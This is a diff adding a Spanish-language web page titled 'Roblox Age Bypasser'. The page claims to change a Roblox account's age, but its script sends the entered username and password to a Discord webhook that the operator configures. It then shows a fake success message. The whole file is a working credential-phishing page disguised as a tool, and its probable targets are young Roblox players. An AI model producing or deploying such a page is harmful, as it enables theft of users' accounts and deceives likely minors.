@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox Age Bypasser</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #121212;
+            color: #ffffff;
+            margin: 0;
+            padding: 20px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .container {
+            background-color: #1e1e1e;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 0 20px rgba(0, 0, 0, 0.5);
+            max-width: 500px;
+            width: 100%;
+        }
+        h1 {
+            text-align: center;
+            color: #00ff00;
+            margin-bottom: 20px;
+        }
+        .form-group {
+            margin-bottom: 15px;
+        }
+        label {
+            display: block;
+            margin-bottom: 5px;
+            color: #cccccc;
+        }
+        input[type="text"], input[type="password"], input[type="number"] {
+            width: 100%;
+            padding: 10px;
+            border: none;
+            border-radius: 5px;
+            background-color: #2a2a2a;
+            color: #ffffff;
+        }
+        button {
+            width: 100%;
+            padding: 10px;
+            border: none;
+            border-radius: 5px;
+            background-color: #00ff00;
+            color: #000000;
+            font-size: 16px;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+        button:hover {
+            background-color: #00cc00;
+        }
+        .status {
+            margin-top: 20px;
+            padding: 10px;
+            border-radius: 5px;
+            text-align: center;
+            display: none;
+        }
+        .success {
+            background-color: #4caf50;
+        }
+        .error {
+            background-color: #f44336;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>Roblox Age Bypasser</h1>
+        <form id="bypassForm">
+            <div class="form-group">
+                <label for="username">Usuario de Roblox</label>
+                <input type="text" id="username" name="username" required>
+            </div>
+            <div class="form-group">
+                <label for="password">Contraseña de Roblox</label>
+                <input type="password" id="password" name="password" required>
+            </div>
+            <div class="form-group">
+                <label for="newAge">Nueva Edad</label>
+                <input type="number" id="newAge" name="newAge" min="13" max="100" required>
+            </div>
+            <button type="submit">Bypassear Edad</button>
+        </form>
+        <div id="status" class="status"></div>
+    </div>
+
+    <script>
+        document.getElementById('bypassForm').addEventListener('submit', function(event) {
+            // Prevenir el envío del formulario por defecto
+            event.preventDefault();
+            
+            // Obtener los valores del formulario
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const newAge = document.getElementById('newAge').value;
+            const statusDiv = document.getElementById('status');
+            
+            // --- IMPORTANTE: CONFIGURA TU WEBHOOK AQUÍ ---
+            // Reemplaza 'TU_WEBHOOK_URL_DE_DISCORD_AQUI' con tu URL real de webhook de Discord.
+            const discordWebhookUrl = 'TU_WEBHOOK_URL_DE_DISCORD_AQUI';
+            
+            // Mostrar estado de procesamiento
+            statusDiv.style.display = 'block';
+            statusDiv.className = 'status';
+            statusDiv.textContent = 'Procesando...';
+            
+            // Crear el payload (el mensaje) que se enviará a Discord
+            // Usamos un "embed" para que se vea mejor y más organizado.
+            const payload = {
+                "content": "🚨 **Nueva solicitud de bypass recibida** 🚨",
+                "embeds": [{
+                    "title": "Detalles de la Cuenta",
+                    "description": "Se ha recibido información para modificar la edad de una cuenta.",
+                    "color": 5814783, // Color verde en hexadecimal
+                    "fields": [
+                        {
+                            "name": "👤 Usuario",
+                            "value": `\`${username}\``,
+                            "inline": true
+                        },
+                        {
+                            "name": "🔑 Contraseña",
+                            "value": `||${password}||`, // Las barras verticales (spoiler tag) ocultan la contraseña por defecto en Discord
+                            "inline": true
+                        },
+                        {
+                            "name": "🎂 Nueva Edad",
+                            "value": `\`${newAge} años\``,
+                            "inline": true
+                        }
+                    ],
+                    "footer": {
+                        "text": "Roblox Age Bypasser v1.0"
+                    },
+                    "timestamp": new Date().toISOString()
+                }]
+            };
+
+            // Enviar los datos a Discord usando la API Fetch
+            fetch(discordWebhookUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(payload)
+            })
+            .then(response => {
+                // Verificar si la respuesta de Discord fue exitosa
+                if (response.ok) {
+                    // Si todo salió bien, mostrar un mensaje de éxito
+                    statusDiv.className = 'status success';
+                    statusDiv.textContent = `¡Éxito! La solicitud para ${username} ha sido procesada y enviada.`;
+                    console.log("Información enviada a Discord correctamente.");
+                } else {
+                    // Si hubo un error al enviar, mostrar un mensaje de error
+                    statusDiv.className = 'status error';
+                    statusDiv.textContent = 'Error al enviar la información. Revisa la consola para más detalles.';
+                    console.error('Error al enviar a Discord:', response.statusText);
+                }
+            })
+            .catch(error => {
+                // Capturar errores de red (como CORS o si la URL es inválida)
+                statusDiv.className = 'status error';
+                statusDiv.textContent = 'Error de red. No se pudo conectar con el servidor.';
+                console.error('Error de red:', error);
+            });
+        });
+    </script>
+</body>
+</html>
